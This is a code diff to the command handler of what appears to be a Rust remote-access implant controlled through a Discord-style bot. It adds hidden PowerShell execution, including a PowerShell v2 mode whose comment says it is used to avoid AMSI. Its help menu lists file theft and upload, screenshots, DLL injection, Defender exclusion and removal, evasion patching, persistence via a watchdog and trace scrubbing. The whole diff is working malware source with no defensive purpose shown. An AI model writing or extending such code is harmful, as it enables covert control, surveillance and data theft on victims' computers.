@@ -9,6 +9,59 @@ use super::run::{restart, Ctx};
 use super::util::{is_elevated, is_hex64, pe_is_dll, sandbox_score, uptime, valid_pe};
 use super::VERSION;
 
+/// Cmdlet shape (Verb-Noun, `$env:`, common verbs) selects PowerShell.
+fn looks_ps(s: &str) -> bool {
+    let first = s.split_whitespace().next().unwrap_or("");
+    let verb = first
+        .split_once('-')
+        .map(|(v, _)| v)
+        .filter(|v| {
+            v.chars()
+                .next()
+                .map(|c| c.is_ascii_uppercase())
+                .unwrap_or(false)
+        })
+        .is_some();
+    verb || s.contains("$env:") || s.contains("Get-") || s.contains("Select-")
+}
+
+fn run_ps(line: &str, v2: bool) -> cmd::Out {
+    let mut v = vec![
+        "powershell".to_string(),
+        "-nop".into(),
+        "-w".into(),
+        "hidden".into(),
+    ];
+    if v2 {
+        // PSv2 has no AMSI at all
+        v.push("-v".into());
+        v.push("2".into());
+    }
+    v.push("-c".into());
+    v.push(line.to_string());
+    let (code, so, se, to, trunc) = cmd::run_process(&v);
+    let mut s = String::from_utf8_lossy(&so).into_owned();
+    if !se.is_empty() {
+        s.push_str(&String::from_utf8_lossy(&se));
+    }
+    if trunc {
+        s.push_str("\n[output truncated]");
+    }
+    if to {
+        s.push_str("\n[timeout]");
+    }
+    if s.is_empty() {
+        s = format!("[exit {code}]");
+    }
+    let mut o = cmd::Out::t(s).code();
+    o = o.lvl(if code == 0 {
+        cmd::Level::Success
+    } else {
+        cmd::Level::Error
+    });
+    o
+}
+
 pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out {
     let mut out = cmd::Out::default();
     let rest = cmd.trim_start_matches('!');
@@ -60,18 +113,34 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             if s.get("token_err").is_some() {
                 rows.push(("TOKEN".into(), "placeholder".into()));
             }
-            // two pairs per row; a long value takes the row alone
-            let pair = |a: &(String, String), b: Option<&(String, String)>| match b {
-                Some(b) if a.1.len() <= 14 && b.1.len() <= 14 => {
-                    format!("{:<10}{:<14}| {:<10}{}", a.0, a.1, b.0, b.1)
-                }
-                _ => format!("{:<10}{}", a.0, a.1),
-            };
+            if let Some(d) = s.get("died") {
+                rows.push(("DIED".into(), d));
+            }
+            if let Some(x) = s.get("last_exit") {
+                rows.push(("LAST EXIT".into(), x));
+            }
+            // two pairs per row; a long value takes the row alone and the
+            // next row stays available for pairing
             let mut lines = Vec::new();
-            let mut it = rows.iter();
-            while let Some(a) = it.next() {
-                let b = it.next();
-                lines.push(pair(a, b));
+            let mut i = 0;
+            while i < rows.len() {
+                let (k, v) = &rows[i];
+                if v.len() > 14 {
+                    lines.push(format!("{k:<10}{v}"));
+                    i += 1;
+                } else if i + 1 < rows.len() && rows[i + 1].1.len() <= 14 {
+                    lines.push(format!(
+                        "{:<10}{:<14}| {:<10}{}",
+                        k,
+                        v,
+                        rows[i + 1].0,
+                        rows[i + 1].1
+                    ));
+                    i += 2;
+                } else {
+                    lines.push(format!("{k:<10}{v}"));
+                    i += 1;
+                }
             }
             out.text = lines.join("\n");
             out.code = true;
@@ -117,44 +186,44 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                 ("!ls", "this host"),
                 ("!all <cmd>", "every host"),
                 ("!sel <node|host> <cmd>", "matching hosts"),
-                ("!host <substr> <cmd>", "hostname contains"),
+                ("!host <substr> <cmd>", "name contains"),
+                ("a bare line works:", "!sel 12ab Get-ChildItem"),
                 ("", ""),
-                ("-- session", ""),
-                ("!status", "health summary"),
+                ("-- run", ""),
+                ("<line>", "builtin, shell or PowerShell"),
+                ("!shell <line>", "own shell: | ; && > %VAR%"),
+                ("!cmd <line>", "cmd /c line"),
+                ("!psh <line>", "PowerShell hidden"),
+                ("!psh2 <line>", "PowerShell v2"),
+                ("!exec <prog> [args]", "direct spawn"),
+                ("", ""),
+                ("-- files", ""),
+                ("!get <path>", "download"),
+                ("!put <path> + attachment", "upload"),
+                ("!screenshot", "screen capture"),
+                ("", ""),
+                ("-- agent", ""),
+                ("!status", "health, last exit"),
                 ("!ip", "public IP"),
                 ("!sleep <s>", "park the link"),
                 ("!kill", "kill the running command"),
                 ("!exit", "stop this agent"),
                 ("", ""),
-                ("-- exec", ""),
-                ("!shell <line>", "own shell: | ; && > %VAR%"),
-                ("!cmd <line>", "cmd /c line"),
-                ("!exec <prog> [args]", "direct spawn"),
-                ("!psh <line>", "PowerShell hidden"),
-                ("!psh2 <line>", "PowerShell v2 (no AMSI)"),
-                ("", ""),
-                ("-- files", ""),
-                ("!get <path>", "download a file"),
-                ("!put <path> + attachment", "upload a file"),
-                ("!screenshot", "screen capture"),
-                ("", ""),
-                ("-- access", ""),
-                ("!allow <id|all|clear>", "allowlist senders"),
-                ("!deny <id>", "drop from the allowlist"),
-                ("!token [<t>|clear]", "override the bot token"),
+                ("-- more", ""),
+                ("!allow <id|all|clear>", "allowlist"),
+                ("!deny <id>", "drop from allowlist"),
+                ("!token [<t>|clear]", "bot token"),
                 ("!guild <id>", "switch guild"),
                 ("!chan <id>", "pin channel"),
-                ("", ""),
-                ("-- maintenance", ""),
                 ("!update <src> <hmac>", "signed update"),
-                ("!rollback", "restore the previous image"),
+                ("!rollback", "restore previous"),
                 ("!watchdog [on|system|off]", "recovery task"),
                 ("!evasion", "patch state"),
-                ("!clean", "scrub leftover files"),
-                ("!defender [status|list|exclude|remove]", "Defender state"),
+                ("!clean", "scrub files"),
+                ("!defender [status|list|exclude|remove]", "Defender"),
                 ("!inject <pid> <dll>", "load a DLL"),
-                ("!mods <pid>", "list modules"),
-                ("!uninstall", "remove everything"),
+                ("!mods <pid>", "modules"),
+                ("!uninstall", "remove all"),
             ];
             out.text = rows
                 .iter()
@@ -174,35 +243,19 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
         "shell" => out = cmd::run_shell(arg),
         "cmd" => out = cmd::run_cmd(arg),
         "exec" => out = cmd::run(arg.trim_start_matches('!')),
-        "psh" | "psh2" => {
-            let mut v = vec![
-                "powershell".to_string(),
-                "-nop".into(),
-                "-w".into(),
-                "hidden".into(),
-            ];
-            if name == "psh2" {
-                // PSv2 has no AMSI at all
-                v.push("-v".into());
-                v.push("2".into());
-            }
-            v.push("-c".into());
-            v.push(arg.to_string());
-            let (code, so, se, to, trunc) = cmd::run_process(&v);
-            out.text = String::from_utf8_lossy(&so).into_owned();
-            if !se.is_empty() {
-                out.text.push_str(&String::from_utf8_lossy(&se));
-            }
-            if trunc {
-                out.text.push_str("\n[output truncated]");
-            }
-            if to {
-                out.text.push_str("\n[timeout]");
-            }
-            if out.text.is_empty() {
-                out.text = format!("[exit {code}]");
+        // one entry point: builtin, else shell, else PowerShell for cmdlets.
+        // A selector tail without "!" lands here, so "!sel 12ab Get-ChildItem"
+        // works without knowing the tiers.
+        "run" | "r" => {
+            if arg.trim().is_empty() {
+                out.text = "usage: <line> — e.g. !sel 12ab Get-ChildItem".into();
+            } else if looks_ps(arg) {
+                out = run_ps(arg, false);
+            } else {
+                out = cmd::run_shell(arg);
             }
         }
+        "psh" | "psh2" => out = run_ps(arg, name == "psh2"),
         "evasion" => {
             let st = os::evasion::apply_all();
             out.text = format!(
@@ -544,6 +597,11 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
         "exit" => {
             let c = ctx.chan.lock().unwrap().clone();
             let _ = ctx.client.send_text(&c, "bye");
+            {
+                let mut s = ctx.st.lock().unwrap();
+                s.set("exited", "1");
+                s.flush();
+            }
             std::process::exit(0);
         }
         "screenshot" => out = cmd::screenshot_file(),
